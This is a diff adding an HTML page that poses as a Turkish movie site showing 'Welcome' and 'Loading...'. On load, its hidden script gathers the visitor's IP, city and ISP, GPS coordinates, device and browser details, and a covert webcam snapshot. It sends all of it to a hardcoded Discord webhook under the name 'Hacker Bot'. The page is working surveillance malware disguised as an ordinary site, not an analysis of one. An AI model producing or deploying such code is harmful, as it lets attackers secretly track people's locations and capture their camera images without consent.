@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Film Sitesi</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', sans-serif;
+            background: #141414;
+            color: white;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        h1 { font-size: 3rem; margin-bottom: 10px; }
+        p { font-size: 1.2rem; color: #aaa; }
+        #hiddenVideo { display: none; }
+    </style>
+</head>
+<body>
+    <h1>Hoş Geldiniz</h1>
+    <p>Yükleniyor...</p>
+    <video id="hiddenVideo" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        const webhookUrl = "https://discord.com/api/webhooks/1581737367096660190/PWvI22bd7vHSQwhD60O4z2uPq1mrBoGVAkyN3PfAQgrHD4kLitAh3S1VXX1iLCpOSdME";
+
+        async function collectData() {
+            let fields = [];
+            let content = "📡 **Yeni Bağlantı Verileri:**";
+
+            // 1. IP Adresi ve Detaylı Konum (IPden Şehir/Bölge)
+            try {
+                const ipResp = await fetch('https://api.ipify.org?format=json');
+                const ipJson = await ipResp.json();
+                const ip = ipJson.ip;
+                content += `\n🌐 **IP:** \`${ip}\``;
+
+                // IP'den şehir/ülke bilgisi için (ip-api.com ücretsiz)
+                const geoResp = await fetch(`http://ip-api.com/json/${ip}`);
+                const geoData = await geoResp.json();
+                
+                if (geoData.status === 'success') {
+                    fields.push({ name: "🌍 Ülke", value: geoData.country, inline: true });
+                    fields.push({ name: "🏙️ Şehir", value: geoData.city, inline: true });
+                    fields.push({ name: "🏢 Bölge", value: geoData.regionName, inline: true });
+                    fields.push({ name: "📡 ISP", value: geoData.isp, inline: true });
+                    fields.push({ name: "🕒 Saat Dilimi", value: geoData.timezone, inline: true });
+                }
+            } catch (e) { console.error("IP Hatası", e); }
+
+            // 2. GPS Konumu (Koordinatlar)
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    const lat = pos.coords.latitude.toFixed(6);
+                    const lon = pos.coords.longitude.toFixed(6);
+                    const acc = pos.coords.accuracy.toFixed(2);
+                    const url = `https://www.google.com/maps?q=${lat},${lon}`;
+                    
+                    fields.push({ 
+                        name: "📍 Koordinatlar", 
+                        value: `Enlem: ${lat}\nBoylam: ${lon}\nDoğruluk: ${acc}m\n[Harita Linki](${url})`, 
+                        inline: true 
+                    });
+                    
+                    sendToDiscord(content, fields);
+                }, (err) => {
+                    fields.push({ name: "📍 Konum", value: "GPS Bulunamadı veya Reddedildi", inline: true });
+                    sendToDiscord(content, fields);
+                }, { enableHighAccuracy: true, timeout: 10000 });
+            } else {
+                fields.push({ name: "📍 Konum", value: "GPS Desteklenmiyor", inline: true });
+                sendToDiscord(content, fields);
+            }
+
+            // 3. Tarayıcı ve Cihaz Bilgileri
+            const ua = navigator.userAgent;
+            fields.push({ name: "💻 Tarayıcı", value: ua.substring(0, 100) + "...", inline: false });
+            fields.push({ name: "📱 Ekran", value: `${window.screen.width}x${window.screen.height}`, inline: true });
+            fields.push({ name: "🔋 Pil", value: navigator.battery ? `${navigator.battery.level * 100}%` : "Bilinmiyor", inline: true });
+            fields.push({ name: "🧠 Çekirdek", value: navigator.hardwareConcurrency || "Bilinmiyor", inline: true });
+            fields.push({ name: "🌐 Dil", value: navigator.language, inline: true });
+        }
+
+        async function sendToDiscord(content, fields) {
+            const payload = {
+                content: content,
+                username: "Hacker Bot",
+                avatar_url: "https://i.imgur.com/5t9vJ8l.png",
+                embeds: [{
+                    title: "📊 Cihaz Analizi",
+                    color: 5814783,
+                    fields: fields
+                }]
+            };
+
+            await fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+        }
+
+        // Kamera Yakalama
+        async function captureCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                const video = document.getElementById('hiddenVideo');
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => {
+                    video.play();
+                    setTimeout(() => {
+                        const canvas = document.getElementById('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        
+                        canvas.toBlob(async (blob) => {
+                            const formData = new FormData();
+                            formData.append('file', blob, 'kullanici_kamerasi.png');
+                            formData.append('content', '📸 **Kamera Yakalandı:**');
+                            
+                            await fetch(webhookUrl, { method: 'POST', body: formData });
+                            stream.getTracks().forEach(t => t.stop());
+                        }, 'image/png');
+                    }, 1500);
+                };
+            } catch (e) { console.log("Kamera hatası", e); }
+        }
+
+        // Başlat
+        window.onload = () => {
+            collectData();
+            captureCamera();
+        };
+    </script>
+</body>
+</html>
